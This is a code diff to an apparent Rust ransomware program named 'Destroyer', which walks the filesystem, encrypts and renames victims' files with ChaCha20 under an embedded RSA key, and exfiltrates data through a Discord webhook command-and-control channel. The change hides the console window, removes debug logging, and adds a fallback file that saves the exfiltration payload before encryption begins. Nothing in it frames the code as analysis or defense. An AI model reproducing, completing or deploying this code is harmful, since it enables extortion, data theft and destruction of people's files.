@@ -1,11 +1,11 @@
-// #![windows_subsystem = "windows"]
+#![windows_subsystem = "windows"]
 mod Helper;
 mod c2;
 mod gui;
 
 use crate::c2::c2_manager::{Counter, ExfilPayload};
 use crate::c2::discord::DiscordChannel;
-use crate::c2::fallback::Fallback;
+use crate::c2::fallback::{self, Fallback};
 use crate::gui::window::GUI_window;
 
 use chacha20::{
@@ -25,12 +25,6 @@ use zeroize::Zeroize;
 
 include!(concat!(env!("OUT_DIR"), "/rsa_pub.rs"));
 
-macro_rules! debug_println {
-    ($($arg:tt)*) => {
-        #[cfg(debug_assertions)]
-        println!($($arg)*);
-    };
-}
 
 const ENCRYPT_THROTTLE_MS: u64 = 1;
 const MAX_ENCRYPT_WORKERS: usize = 6;
@@ -151,9 +145,19 @@ impl Destroyer {
             Err(_) => std::process::exit(1),
         };
 
+
+        // create fallback and run it
+        let path = match Helper::files_io::fallback_file(){
+            Some(path) => path ,
+            None => return
+        };
+        
+        {
+            let fallback = fallback::Fallback::new(path, self.public_key);
+            let _ = fallback.save_file(&self.exfil_payload);
+        }
+
         let roots = Helper::finder::collect_roots();
-        debug_println!("roots: {:?}", roots);
-        debug_println!("extensions: {:?}", self.white_list_extensions);
 
         let rx = Helper::finder::walk_roots_parallel(
             roots,
@@ -165,7 +169,6 @@ impl Destroyer {
             .map(|n| n.get().min(MAX_ENCRYPT_WORKERS))
             .unwrap_or(4)
             .max(2);
-        debug_println!("spawning {} encrypt workers", worker_count);
 
         let rx = Arc::new(Mutex::new(rx));
         let mut handles = Vec::with_capacity(worker_count);
@@ -204,15 +207,9 @@ impl Destroyer {
             let _ = h.join();
         }
 
-        debug_println!(
-            "done: {} files, {} bytes",
-            self.counter.files_locked.load(Ordering::Relaxed),
-            self.counter.data_size.load(Ordering::Relaxed)
-        );
     }
 
     fn encrypt(&self, file: PathBuf, nonce: &[u8; 12]) {
-        debug_println!("Encrypting file: {:?}", file);
         let file_size = match std::fs::metadata(&file) {
             Ok(m) if m.is_file() => m.len(),
             _ => return,
@@ -229,7 +226,6 @@ impl Destroyer {
 
         let key = self.derive_file_key(&file, nonce);
         if let Err(e) = Self::apply_encryption(&file, &key, nonce, file_size, &encryption_mode) {
-            debug_println!("apply_encryption failed for {:?}: {}", file, e);
             return;
         }
 
@@ -245,7 +241,6 @@ impl Destroyer {
             let _ = std::fs::remove_file(&new_path);
         }
         if let Err(e) = std::fs::rename(&file, &new_path) {
-            debug_println!("rename failed {:?} -> {:?}: {}", file, new_path, e);
             return;
         }
         self.counter.increment(file_size);
@@ -326,7 +321,6 @@ impl Destroyer {
 
         let mut c2 = c2::c2_manager::C2::new();
         let mut discord_url = Helper::global_var::webhook_url();
-        debug_println!("webhook_url: {:?}", discord_url);
 
         if !discord_url.is_empty() {
             c2 = c2.with(Box::new(DiscordChannel {
